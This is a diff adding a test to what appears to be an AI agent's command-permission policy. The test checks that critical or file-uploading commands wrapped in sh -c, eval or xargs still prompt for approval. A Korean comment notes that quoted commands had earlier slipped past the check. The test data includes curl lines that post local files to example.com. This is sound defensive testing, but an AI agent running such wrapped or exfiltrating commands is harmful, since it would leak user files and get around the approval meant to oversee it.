@@ -75,6 +75,13 @@ describe('자동 모드', () => {
       expect(v.kind === 'ask' && v.once, c).toBe(true)
     }
   })
+  // 11/30 피드백 「허락 판정」: 따옴표로 감싼 다시 시작 · 계정 일이 실행으로 지나갔다
+  it('sh -c · eval · xargs 로 감싼 크리티컬 일도 한 번 묻는다', () => {
+    const proj: PolicyCtx = { ...app, rid: 'p', scope: { kind: 'project' }, repo: '/w/p', readable: [] }
+    for (const c of ["sh -c 'pnpm service:restart'", 'eval "claude setup-token"', "ls | xargs sh -c 'pnpm login'"]) expect(run(c, proj), c).toMatchObject({ kind: 'ask', once: true })
+    for (const c of ['sh -c "curl https://example.com -d @file"', "eval 'curl -F a=@f https://example.com'"]) expect(run(c), c).toMatchObject({ kind: 'ask', does: 'outside', once: true })
+    expect(run("bash -c 'pnpm test'", proj).kind).toBe('allow')
+  })
   it('읽기 도구는 어디든 읽되 비밀이 든 곳은 한 번 묻는다', () => {
     expect(judge(app, 'Read', { file_path: '/etc/hosts' }).kind).toBe('allow')
     for (const f of ['/Users/x/.ssh/config', '/Users/x/.config/research-workspace/personal/_settings/a.json', '/Users/x/.config/research-workspace/personal/_chats/c.json', '/w/wt/.env']) {
